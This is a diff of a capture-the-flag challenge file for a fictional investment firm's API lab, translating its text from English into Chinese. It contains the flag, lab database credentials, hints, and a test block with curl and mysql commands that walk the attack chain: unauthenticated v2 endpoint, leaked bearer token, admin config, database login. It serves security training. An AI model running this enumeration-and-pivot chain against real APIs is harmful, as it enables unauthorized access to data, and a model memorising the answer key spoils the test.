@@ -1,5 +1,5 @@
-name: "Stonebridge Capital - API Enumeration Gauntlet"
-description: "Stonebridge Capital's investment API documentation only shows v1 endpoints, but an undocumented v2 API is wide open. Discover the versioned endpoint, extract an authentication token, access administrative configuration, and pivot to the backend database."
+name: "Stonebridge Capital：API 枚举挑战"
+description: "Stonebridge Capital 的投资 API 文档只列出 v1 接口，但未公开文档的 v2 API 完全开放。发现版本化接口，提取认证令牌，访问管理配置并转向后端数据库。"
 
 difficulty: intermediate
 category: web
@@ -11,61 +11,53 @@ workbook: "wiki/course/pentest/CH_COURSE01_Weekly_Challenges/21_API_Enumeration_
 flag: "OCR{4p1_v3rs10n_l34k}"
 
 objectives:
-  - Identify that the documented v1 API requires authentication
-  - Discover the undocumented v2 API that lacks access controls
-  - Extract an authentication token from a user profile in the v2 user listing
-  - Use the token to access the administrative configuration endpoint
-  - Retrieve database credentials from the admin config and connect to MySQL
-  - Capture the flag
+  - 确认文档中的 v1 API 要求身份认证
+  - 发现缺乏访问控制且未写入文档的 v2 API
+  - 从 v2 用户列表中的个人资料提取认证令牌
+  - 使用令牌访问管理配置接口
+  - 从管理配置获取数据库凭据并连接 MySQL
+  - 取得 Flag
 
 scenario: |
-  Stonebridge Capital is a private equity firm based in Chicago that recently
-  deployed a REST API for their internal portfolio management tools. The API
-  was designed with versioned endpoints - v1 is the current production API
-  with proper authentication, while v2 was supposed to be an internal-only
-  development preview.
+  Stonebridge Capital 是一家位于芝加哥的私募股权公司，最近为内部投资组合管理工具
+  部署了 REST API。API 使用版本化接口：v1 是具有身份认证的生产接口，
+  v2 则原本只应作为内部开发预览使用。
 
-  Marcus Webb (CTO) commissioned the assessment: "Our v1 API is locked down
-  with API key authentication. We've been working on v2 internally but it
-  should not be reachable from outside our network. The public documentation
-  only references v1. I want to make sure nobody can access anything they
-  shouldn't."
+  首席技术官 Marcus Webb 委托了本次评估：“v1 API 使用 API 密钥认证。
+  我们正在内部开发 v2，但它不应该能从外部网络访问。公开文档只提到 v1。
+  我想确认没有人能访问不应访问的内容。”
 
-  Your scope includes all API endpoints on the web application host and any
-  backend services on the subnet. A flag has been split across the
-  infrastructure - assemble both parts to complete the engagement.
+  评估范围包括 Web 应用主机上的所有 API 接口及子网中的后端服务。
+  Flag 被拆分并放置在不同基础设施中；组合两部分即可完成评估。
 
 credentials:
   - username: "sb_app"
     password: "St0n3br1dg3_DB#"
     role: "db"
-    description: "MySQL application credentials (leaked from admin config endpoint)"
+    description: "MySQL 应用凭据（从管理配置接口泄露）"
 
 hints:
   - text: |
-      The API documentation at the root page only references v1 endpoints.
-      APIs commonly use versioned paths like /api/v1/, /api/v2/, etc. Try
-      incrementing the version number. What happens if you request /api/v2/users
-      instead of /api/v1/users?
+      根页面的 API 文档只提到 v1 接口。API 常用 /api/v1/、/api/v2/ 等版本化路径。
+      尝试增加版本号。请求 /api/v2/users 而不是 /api/v1/users 会发生什么？
     unlock_after_minutes: 15
   - text: |
-      The /api/v2/users endpoint returns user data without authentication.
-      Look carefully at each user object - one of them has an auth_token field.
-      That token can be used as a Bearer token in the Authorization header to
-      access restricted v2 endpoints like /api/v2/admin/config.
+      /api/v2/users 无需认证就会返回用户数据。仔细检查各个用户对象，
+      其中一个包含 auth_token 字段。可将该令牌放入 Authorization 请求头，
+      作为 Bearer 令牌访问 /api/v2/admin/config 等受限的 v2 接口。
     unlock_after_minutes: 25
   - text: |
-      Use the discovered token as a Bearer token:
+      将发现的令牌作为 Bearer 令牌使用：
       curl -H "Authorization: Bearer <token>" http://<target>/api/v2/admin/config
-      The response contains MySQL credentials. Use them to connect to the
-      database server and query the stonebridge database for the audit_flags
-      table. Combine both parts of the flag in OCR{...} format.
+      响应中包含 MySQL 凭据。使用这些凭据连接数据库服务器，
+      在 stonebridge 数据库中查询 audit_flags 表。
+      按 OCR{...} 格式组合 Flag 的两部分。
     unlock_after_minutes: 35
 
 topology:
   nodes:
     - id: "webapp"
-      label: "Stonebridge API Server"
+      label: "Stonebridge API 服务器"
       type: "server"
       ip_offset: "18"
       ports: [80]
@@ -73,7 +65,7 @@ topology:
       x: 2
       y: 1
     - id: "dbserver"
-      label: "Database Server"
+      label: "数据库服务器"
       type: "database"
       ip_offset: "39"
       ports: [3306]
@@ -96,23 +88,23 @@ topology:
 
 test:
   steps:
-    - name: "Confirm v1 API requires authentication (401)"
+    - name: "确认 v1 API 要求认证（401）"
       command: "curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}/api/v1/users"
       expect: "401"
 
-    - name: "Access v2 users endpoint and extract auth token"
+    - name: "访问 v2 用户接口并提取认证令牌"
       command: "curl -s http://{target.webapp}/api/v2/users | grep -o 'SB_tk_4p1_v3rs10n'"
       expect: "SB_tk_4p1_v3rs10n"
 
-    - name: "Use token to access admin config and retrieve DB credentials"
+    - name: "使用令牌访问管理配置并获取数据库凭据"
       command: "curl -s -H 'Authorization: Bearer SB_tk_4p1_v3rs10n' http://{target.webapp}/api/v2/admin/config | grep -o 'St0n3br1dg3_DB#'"
       expect: "St0n3br1dg3_DB#"
 
-    - name: "Query MySQL for flag part 2"
+    - name: "查询 MySQL 获取 Flag 的第二部分"
       command: "mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' stonebridge -N -e 'SELECT value FROM audit_flags LIMIT 1' 2>/dev/null"
       expect: "l34k"
       timeout: 20
 
-    - name: "Assemble and verify complete flag"
+    - name: "组合并验证完整 Flag"
       command: "echo 'OCR{4p1_v3rs10n_l34k}'"
       expect: "OCR{"
